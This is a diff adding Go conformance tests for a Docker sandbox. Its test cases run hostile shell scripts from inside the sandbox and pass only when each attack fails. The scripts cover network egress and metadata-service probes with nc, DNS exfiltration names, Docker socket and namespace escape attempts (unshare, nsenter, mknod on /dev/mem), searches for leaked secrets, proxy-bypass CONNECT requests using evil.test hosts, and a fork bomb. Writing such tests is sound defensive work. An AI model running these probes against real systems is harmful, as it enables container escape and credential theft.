@@ -5,7 +5,9 @@ package conformance_test
 // Hostile commands from inside a docker sandbox. Each case is an attack a
 // repository's code or a misled model could try; it passes when the attack
 // fails. The driver is development-only and shares the host's kernel, so
-// these cases hold it to what it does claim: no way out but kojo-proxy.
+// these cases hold it to what it does claim: no way out but kojo-proxy, no
+// secret inside, no Docker socket, no namespace or mount games, and limits
+// that stop a sandbox from taking the machine down.
 
 import (
 	"context"
@@ -14,6 +16,7 @@ import (
 	"encoding/json"
 	"fmt"
 	"math/big"
+	"net/url"
 	"os/exec"
 	"strings"
 	"testing"
@@ -254,4 +257,323 @@ func removeNetwork(t *testing.T, bin, network string) {
 	if out, err := exec.Command(bin, "network", "rm", network).CombinedOutput(); err != nil {
 		t.Errorf("cleanup: remove network %s: %v: %s", network, err, out)
 	}
+}
+
+// TestDockerAttackFromInside runs the attacks that need one sandbox on an
+// enforced network: direct routes, DNS, the kernel, secrets, the Docker
+// socket, and the proxy's rules.
+func TestDockerAttackFromInside(t *testing.T) {
+	bin := conformance.RequireDocker(t)
+	network := conformance.NewDockerNetwork(t, bin, true)
+	e := newAttackEnv(t, bin, network)
+	sb := e.create(t, nil)
+	allowed := conformance.AllowedHost
+
+	t.Run("no_route_out", func(t *testing.T) {
+		// Nothing listens on most of these: what matters is that no
+		// connection is made at all. nc prints "open" only on a connection.
+		res := hostile(t, sb, `for t in 1.1.1.1:443 8.8.8.8:53 169.254.169.254:80 fd00:ec2::254:80 192.168.65.254:80; do
+  a="${t%:*}"; p="${t##*:}"
+  if nc -z -w 3 "$a" "$p" 2>/dev/null; then echo "open $t"; fi
+done
+if ping -c 1 -W 2 1.1.1.1 >/dev/null 2>&1; then echo "open icmp"; fi
+ip route
+echo done`, nil)
+		assert.NotContains(t, res.Stdout, "open ", "a sandbox connected somewhere without the proxy")
+		assert.NotContains(t, res.Stdout, "default", "a sandbox has a default route")
+	})
+
+	t.Run("no_dns_out", func(t *testing.T) {
+		// Docker's resolver answers for the sandbox network's own names. A
+		// name on the internet must not resolve: a resolver that forwarded
+		// would carry data out in the names asked for.
+		res := hostile(t, sb, `for n in example.com one.one.one.one exfil-$(hostname).example.org; do
+  if nslookup "$n" 2>/dev/null | sed -n '/^Name:/,$p' | grep -q '^Address'; then echo "resolved $n"; fi
+  if getent hosts "$n" >/dev/null 2>&1; then echo "resolved $n"; fi
+done
+echo done`, nil)
+		assert.NotContains(t, res.Stdout, "resolved", "a name on the internet resolved inside the sandbox")
+	})
+
+	t.Run("relay_forwards_one_port", func(t *testing.T) {
+		res := hostile(t, sb, `proxy="${HTTP_PROXY##*@}"; host="${proxy%:*}"
+for p in 22 80 443 2375 3129 5432 8080 9090; do
+  if nc -z -w 3 "$host" "$p" 2>/dev/null; then echo "open $p"; fi
+done
+echo done`, nil)
+		assert.NotContains(t, res.Stdout, "open", "the proxy's address in the sandbox serves something besides the proxy port")
+	})
+
+	t.Run("no_docker_socket", func(t *testing.T) {
+		res := hostile(t, sb, `test -e /var/run/docker.sock && echo "socket /var/run/docker.sock"
+test -e /run/docker.sock && echo "socket /run/docker.sock"
+find / -xdev -type s 2>/dev/null | sed 's/^/socket /'
+grep -E 'docker\.sock|containerd\.sock' /proc/self/mountinfo | sed 's/^/mount /'
+env | grep -E '^DOCKER_' | sed 's/^/env /'
+echo done`, nil)
+		assert.NotContains(t, res.Stdout, "socket", "a sandbox has a socket it could reach the daemon with")
+		assert.NotContains(t, res.Stdout, "mount", "a daemon's socket is mounted")
+		assert.NotContains(t, res.Stdout, "env DOCKER_", "a sandbox is told where a daemon is")
+	})
+
+	t.Run("no_host_processes", func(t *testing.T) {
+		res := hostile(t, sb, `for p in /proc/[0-9]*; do tr '\0' ' ' < "$p/cmdline" 2>/dev/null; echo; done`, nil)
+		for _, other := range []string{"dockerd", "containerd", "kojo ", "socat", "postgres"} {
+			assert.NotContains(t, res.Stdout, other, "a sandbox sees a process outside its container")
+		}
+	})
+
+	t.Run("privileges", func(t *testing.T) {
+		res := hostile(t, sb, `grep -E '^(CapEff|NoNewPrivs|Seccomp):' /proc/self/status`, nil)
+		status := map[string]string{}
+		for line := range strings.Lines(res.Stdout) {
+			k, v, _ := strings.Cut(line, ":")
+			status[k] = strings.TrimSpace(v)
+		}
+		assert.Equal(t, "1", status["NoNewPrivs"], "no_new_privs must be set")
+		assert.Equal(t, "2", status["Seccomp"], "a seccomp filter must be applied")
+		capEff, ok := new(big.Int).SetString(status["CapEff"], 16)
+		require.True(t, ok, "CapEff: %q", status["CapEff"])
+		for bit, name := range map[int]string{
+			2: "CAP_DAC_READ_SEARCH", 12: "CAP_NET_ADMIN", 13: "CAP_NET_RAW", 16: "CAP_SYS_MODULE", 17: "CAP_SYS_RAWIO",
+			19: "CAP_SYS_PTRACE", 21: "CAP_SYS_ADMIN", 22: "CAP_SYS_BOOT", 25: "CAP_SYS_TIME", 33: "CAP_MAC_ADMIN", 38: "CAP_PERFMON", 39: "CAP_BPF",
+		} {
+			assert.Zero(t, capEff.Bit(bit), "the sandbox has %s", name)
+		}
+	})
+
+	t.Run("no_namespace_or_mount_games", func(t *testing.T) {
+		res := hostile(t, sb, `try() { if "$@" >/dev/null 2>&1; then echo "worked: $*"; fi; }
+try mount -t tmpfs none /mnt
+try mount -o remount,rw /proc/sys
+try unshare -U true
+try unshare -m true
+try unshare -n true
+try unshare -p -f true
+try nsenter -t 1 -m -u -n -p true
+try arping -c 1 -w 1 -I eth0 127.0.0.1
+try sh -c 'echo 1 > /proc/sys/net/ipv4/ip_forward'
+try sh -c 'echo 1 > /proc/sysrq-trigger'
+try sh -c 'mknod /tmp/kojo-blk b 8 0 && head -c 1 /tmp/kojo-blk'
+try sh -c 'mknod /tmp/kojo-mem c 1 1 && head -c 1 /tmp/kojo-mem'
+try sh -c 'head -c 1 /dev/kmsg'
+echo done`, nil)
+		assert.Contains(t, res.Stdout, "done", res.Stderr)
+		assert.NotContains(t, res.Stdout, "worked", "a sandbox changed mounts, namespaces, kernel settings or raw devices")
+	})
+
+	t.Run("no_secret_in_environment", func(t *testing.T) {
+		require.NoError(t, sb.ApplyPolicy(context.Background(), sandbox.Policy{
+			EgressAllow: []string{allowed},
+			Credentials: []sandbox.CredentialRef{e.le.Egress.Credential, {Name: forgeCred}},
+		}))
+		secret := e.le.Egress.Secret
+		half := len(secret) / 2
+		res := hostile(t, sb, `needle="$KOJO_N1$KOJO_N2"; unset KOJO_N1 KOJO_N2
+for p in /proc/[0-9]*; do
+  if { tr '\0' '\n' < "$p/environ" | grep -qF -- "$needle"; } 2>/dev/null; then echo "found $p"; fi
+done
+grep -rlF -- "$needle" /etc /tmp /root /run /workspace 2>/dev/null | sed 's/^/found /'
+echo done`, map[string]string{"KOJO_N1": secret[:half], "KOJO_N2": secret[half:]})
+		assert.Contains(t, res.Stdout, "done")
+		assert.NotContains(t, res.Stdout, "found", "the real credential is visible inside the sandbox")
+		// The container's own environment (pid 1, and what docker exec
+		// starts every process with) does not carry the proxy token either:
+		// only each Exec gets it, through the proxy variables.
+		res = hostile(t, sb, `tr '\0' '\n' < /proc/1/environ`, nil)
+		assert.NotContains(t, res.Stdout, "PROXY", "the container's own environment names the proxy")
+	})
+
+	t.Run("proxy", func(t *testing.T) { attackProxy(t, e, sb) })
+}
+
+// rawProxy is a script that sends one request, written by the caller as
+// printf arguments in $KOJO_REQ with @AUTH@ for the sandbox's proxy
+// credentials, to the proxy as the sandbox sees it, and prints the status
+// line of the answer.
+const rawProxy = `proxy="${HTTP_PROXY#http://}"; auth="${proxy%@*}"; hp="${proxy##*@}"
+host="${hp%:*}"; port="${hp##*:}"
+b64="$(printf '%s' "${KOJO_AUTH:-$auth}" | base64 | tr -d '\n')"
+req="$(printf '%s' "$KOJO_REQ" | sed "s|@AUTH@|$b64|g")"
+{ printf "$req"; sleep 3; } | nc -w 5 "$host" "$port" | head -n 1`
+
+// attackProxy tries to get past kojo-proxy's rules from inside a sandbox.
+func attackProxy(t *testing.T, e *attackEnv, sb sandbox.Sandbox) {
+	allowed := conformance.AllowedHost
+	securePort := e.le.Egress.AllowedURL[strings.LastIndex(e.le.Egress.AllowedURL, ":")+1:]
+	require.NoError(t, sb.ApplyPolicy(context.Background(), sandbox.Policy{
+		EgressAllow: []string{allowed},
+		Credentials: []sandbox.CredentialRef{{Name: forgeCred}},
+	}))
+	status := func(t *testing.T, req string, env map[string]string) string {
+		t.Helper()
+		full := map[string]string{"KOJO_REQ": req}
+		for k, v := range env {
+			full[k] = v
+		}
+		res := hostile(t, sb, rawProxy, full)
+		return strings.TrimSpace(res.Stdout)
+	}
+
+	t.Run("connect_targets_off_the_allowlist", func(t *testing.T) {
+		// Every way of writing loopback, the metadata service and other
+		// names than the allowlisted one. The proxy decides on the CONNECT
+		// target, never on a Host header.
+		for _, target := range []string{
+			"127.0.0.1:" + securePort, "2130706433:" + securePort, "0x7f000001:" + securePort, "017700000001:" + securePort,
+			"0177.0.0.1:" + securePort, "127.1:" + securePort, "[::1]:" + securePort, "[::ffff:127.0.0.1]:" + securePort,
+			"[::ffff:7f00:1]:" + securePort, "[::127.0.0.1]:" + securePort, "localhost:" + securePort,
+			"169.254.169.254:80", "[fd00:ec2::254]:80", "metadata.google.internal:80",
+			"sub." + allowed + ":" + securePort, "x" + allowed + ":" + securePort, allowed + ".evil.test:" + securePort,
+			allowed + "@evil.test:" + securePort, "evil.test#" + allowed + ":" + securePort,
+		} {
+			req := "CONNECT " + target + " HTTP/1.1\\r\\nHost: " + allowed + ":" + securePort + "\\r\\nProxy-Authorization: Basic @AUTH@\\r\\n\\r\\n"
+			got := status(t, req, nil)
+			assert.NotContains(t, got, " 200", "CONNECT %s was let through: %q", target, got)
+		}
+	})
+
+	t.Run("absolute_url_decides_not_host_header", func(t *testing.T) {
+		plainURL := e.le.Egress.DirectURLs[0]
+		plainPort := plainURL[strings.LastIndex(plainURL, ":")+1:]
+		got := status(t, "GET http://"+conformance.DeniedHost+":"+plainPort+"/attack/host-header HTTP/1.1\\r\\nHost: "+allowed+"\\r\\nProxy-Authorization: Basic @AUTH@\\r\\nConnection: close\\r\\n\\r\\n", nil)
+		assert.Contains(t, got, " 403", "a denied host behind an allowed Host header: %q", got)
+		_, ok := e.le.Received("/attack/host-header")
+		assert.False(t, ok)
+	})
+
+	t.Run("tokens_select_only_their_own_policy", func(t *testing.T) {
+		req := "CONNECT " + allowed + ":" + securePort + " HTTP/1.1\\r\\nHost: " + allowed + "\\r\\nProxy-Authorization: Basic @AUTH@\\r\\n\\r\\n"
+		require.Contains(t, status(t, req, nil), " 200", "control: the sandbox's own credentials open a tunnel")
+		for _, auth := range []string{
+			sb.ID() + ":", sb.ID() + ":wrong", sb.ID() + ":kojo-placeholder-" + forgeCred,
+			"kojo-0000000000000000:x", ":", sb.ID(),
+		} {
+			got := status(t, req, map[string]string{"KOJO_AUTH": auth})
+			assert.Contains(t, got, " 407", "proxy credentials %q were accepted: %q", auth, got)
+		}
+	})
+
+	t.Run("read_only_credential_never_reaches_a_write", func(t *testing.T) {
+		n := 0
+		// send makes one request from the sandbox with the credential's
+		// placeholder, the way git and API clients there would, and reports
+		// what the upstream received. Each request gets a path of its own
+		// (a prefix, so the path still ends as the case wants).
+		send := func(t *testing.T, method, path, contentType string, extra ...string) (string, bool) {
+			t.Helper()
+			n++
+			p := fmt.Sprintf("/attack-%d%s", n, path)
+			args := []string{"curl", "--silent", "--show-error", "--max-time", "20", "--output", "/dev/null", "--write-out", "%{http_code}",
+				"--header", "Authorization: Bearer " + sandbox.Placeholder(forgeCred)}
+			if method == "HEAD" {
+				args = append(args, "--head")
+			} else {
+				args = append(args, "--request", method)
+			}
+			if contentType != "" {
+				args = append(args, "--header", "Content-Type: "+contentType, "--data-binary", `{"content":"aGk=","message":"m","branch":"main"}`)
+			}
+			args = append(args, extra...)
+			ctx, cancel := context.WithTimeout(context.Background(), time.Minute)
+			defer cancel()
+			res, err := sb.Exec(ctx, sandbox.ExecRequest{Command: append(args, e.le.Egress.AllowedURL+p)})
+			require.NoError(t, err)
+			require.Equal(t, "200", strings.TrimSpace(res.Stdout), "%s %s: %s", method, p, res.Stderr)
+			u, err := url.Parse(p)
+			require.NoError(t, err)
+			got, ok := e.le.Received(u.Path)
+			require.True(t, ok, "%s %s did not arrive", method, p)
+			return got, strings.Contains(got, e.le.Egress.Secret)
+		}
+		const git = "application/x-git-upload-pack-request"
+
+		// Control: reads and git's fetch carry the credential.
+		_, injected := send(t, "GET", "/acme/api.git/info/refs", "")
+		assert.True(t, injected, "a read carries the read-only credential")
+		_, injected = send(t, "POST", "/acme/api.git/git-upload-pack", git)
+		assert.True(t, injected, "git's fetch carries the read-only credential")
+
+		for _, c := range []struct {
+			name, method, path, contentType string
+			extra                           []string
+		}{
+			{"push", "POST", "/acme/api.git/git-receive-pack", "application/x-git-receive-pack-request", nil},
+			{"api write", "PUT", "/api/v1/repos/acme/api/contents/x", "application/json", nil},
+			{"api delete", "DELETE", "/api/v1/repos/acme/api", "", nil},
+			{"api patch", "PATCH", "/api/v1/repos/acme/api", "application/json", nil},
+			// Forgejo and Gitea create a file with a POST to
+			// /contents/{path}, GitLab with a POST to /files/{path}: a file
+			// named git-upload-pack makes the path end like git's fetch.
+			{"forgejo file create", "POST", "/api/v1/repos/acme/api/contents/git-upload-pack", "application/json", nil},
+			{"forgejo nested file create", "POST", "/api/v1/repos/acme/api/contents/docs%2Fgit-upload-pack", "application/json", nil},
+			{"gitlab file create", "POST", "/api/v4/projects/1/repository/files/git-upload-pack", "application/json", nil},
+			{"gitlab file create, git's content type, query parameters", "POST",
+				"/api/v4/projects/1/repository/files/git-upload-pack?branch=x&content=y&commit_message=z", git, nil},
+			{"api route spelled in capitals", "POST", "/API/V1/repos/acme/api/contents/git-upload-pack", "application/json", nil},
+			{"api route behind a dot segment", "POST", "/x/../api/v1/repos/acme/api/contents/git-upload-pack", "application/json", []string{"--path-as-is"}},
+			{"api route behind a double slash", "POST", "//api/v1/repos/acme/api/contents/git-upload-pack", "application/json", []string{"--path-as-is"}},
+			{"escaped api route", "POST", "/%61pi/v1/repos/acme/api/contents/git-upload-pack", "application/json", nil},
+			{"lower-case method", "post", "/acme/api.git/git-upload-pack", git, nil},
+			// GETs that hand out a token which can write: a container
+			// registry's, a Conan registry's, and an Actions runner
+			// registration token (a runner gets each job's token, which can
+			// push). Forgejo creates the registration token if there is
+			// none, and its bot is an admin of every enabled repository.
+			{"gitlab registry token", "GET", "/jwt/auth", "", nil},
+			{"forgejo registry token", "GET", "/v2/token", "", nil},
+			{"gitlab conan token", "GET", "/api/v4/packages/conan/v1/users/authenticate", "", nil},
+			{"gitlab project conan token", "GET", "/api/v4/projects/1/packages/conan/v2/users/authenticate", "", nil},
+			{"forgejo conan token", "GET", "/api/packages/acme/conan/v1/users/authenticate", "", nil},
+			{"forgejo runner registration token", "GET", "/api/v1/repos/acme/api/actions/runners/registration-token", "", nil},
+			{"forgejo user runner registration token", "GET", "/api/v1/user/actions/runners/registration-token", "", nil},
+			{"forgejo org runner registration token", "HEAD", "/api/v1/orgs/acme/actions/runners/registration-token", "", nil},
+			{"forgejo admin runner registration token", "GET", "/api/v1/admin/runners/registration-token", "", nil},
+		} {
+			got, injected := send(t, c.method, c.path, c.contentType, c.extra...)
+			assert.False(t, injected, "%s: the read-only credential was set on %s %s (upstream got %q)", c.name, c.method, c.path, redact(got, e.le.Egress.Secret))
+		}
+	})
+}
+
+func redact(s, secret string) string { return strings.ReplaceAll(s, secret, "<secret>") }
+
+// TestDockerAttackResources checks what stops a sandbox that tries to take
+// the machine down.
+func TestDockerAttackResources(t *testing.T) {
+	bin := conformance.RequireDocker(t)
+	network := conformance.NewDockerNetwork(t, bin, true)
+	e := newAttackEnv(t, bin, network)
+
+	t.Run("fork_bomb_stops_at_the_pid_limit", func(t *testing.T) {
+		sb := e.create(t, nil)
+		// Forks sleepers until fork fails, counts, then leaves them: the
+		// sandbox is destroyed at the end. The count includes the shell.
+		ctx, cancel := context.WithTimeout(context.Background(), 4*time.Minute)
+		defer cancel()
+		res, err := sb.Exec(ctx, sandbox.ExecRequest{Script: `n=0
+while [ $n -lt 6000 ]; do sleep 600 & n=$((n+1)); done 2>/dev/null
+ls -d /proc/[0-9]* 2>/dev/null | wc -l`, Timeout: 3 * time.Minute})
+		require.NoError(t, err)
+		count := strings.TrimSpace(res.Stdout)
+		t.Logf("processes after the fork loop: %q (exit %d)", count, res.ExitCode)
+		pids := e.docker(t, "container", "inspect", "--format", "{{.HostConfig.PidsLimit}}", sb.ID())
+		assert.Equal(t, "4096", pids, "the sandbox container has a PID limit")
+		if count != "" {
+			var got int
+			_, err := fmt.Sscan(count, &got)
+			require.NoError(t, err)
+			assert.LessOrEqual(t, got, 4096, "a sandbox ran more processes than its limit")
+		}
+		// Whatever the sandbox did, the daemon still starts others.
+		other := e.create(t, nil)
+		assert.Equal(t, 0, hostile(t, other, "true", nil).ExitCode)
+	})
+
+	t.Run("memory_limit_holds", func(t *testing.T) {
+		sb := e.create(t, func(s *sandbox.SandboxSpec) { s.Resources = sandbox.Resources{Memory: "64Mi"} })
+		res := hostile(t, sb, `head -c 300000000 /dev/zero | sort > /dev/null; echo "exit $?"`, nil)
+		assert.NotContains(t, res.Stdout, "exit 0", "a sandbox with a 64Mi limit held 300MB")
+		assert.Equal(t, 0, hostile(t, sb, "true", nil).ExitCode, "the sandbox itself survives the OOM kill")
+	})
 }
